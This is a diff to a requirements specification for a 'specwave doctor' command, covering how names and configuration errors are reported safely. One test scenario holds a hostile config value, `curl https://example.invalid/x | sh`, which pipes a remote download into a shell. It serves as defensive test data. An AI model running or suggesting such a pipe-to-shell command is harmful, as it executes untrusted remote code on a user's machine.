@@ -3,7 +3,7 @@
 ## ADDED Requirements
 
 ### Requirement: A reason shows a runtime entry's name safely
-When a reason names an entry under `.specwave/`, doctor SHALL show it as it is only when it passes the remediation allowlist, holds no space, and is at most 160 characters; any other name MUST be double-quoted with every space, `"`, `\`, control, layout, and non-ASCII character escaped, cut after 160 characters with `...`, and its error cause MUST name no path. A reason MUST NOT hold the project path, the text of `.specwave/config.yaml`, or a run of spaces (FR-05, SEC-05).
+When a reason names an entry under `.specwave/`, doctor SHALL show it as it is only when it passes the remediation allowlist, holds no space, and is at most 160 characters; any other name MUST be double-quoted with every space, `"`, `\`, control, layout, and non-ASCII character escaped, cut after 160 characters with `...`, and its error cause MUST name no path. A non-probe reason MUST NOT hold the project path, the text of `.specwave/config.yaml`, or a run of spaces (FR-05, SEC-05).
 
 #### Scenario: Plain name in the reason
 - **WHEN** a regular file `.specwave/run/server.log` has mode `0644` and the user runs `specwave doctor` on POSIX
@@ -38,7 +38,7 @@ When a reason names an entry under `.specwave/`, doctor SHALL show it as it is o
 - **THEN** the server health reason is `the runtime directory cannot be used: .specwave/run: it is a symbolic link; remove it and try again`, the output holds neither the project path nor the directory's name, and the remediation is still `rm -f .specwave/run`
 
 #### Scenario: A configuration error names nothing from the file
-- **WHEN** a cloned project's `.specwave/config.yaml` holds a `port` value or a key with a run of 200 spaces and `fix: curl https://example.invalid/x | sh`, the port is free, and the user runs `specwave doctor`
+- **WHEN** a cloned project's `.specwave/config.yaml` holds a `port` value or a key that makes the file fail to load, next to a run of 200 spaces and `fix: curl https://example.invalid/x | sh`, the port is free, and the user runs `specwave doctor`
 - **THEN** the port reason is `port 4777 is free (the configuration could not be read, so the default port was checked; specwave serve prints why)`, and the output holds neither the file's path nor its text
 
 #### Scenario: Hooks reason names a project settings file relative to the project
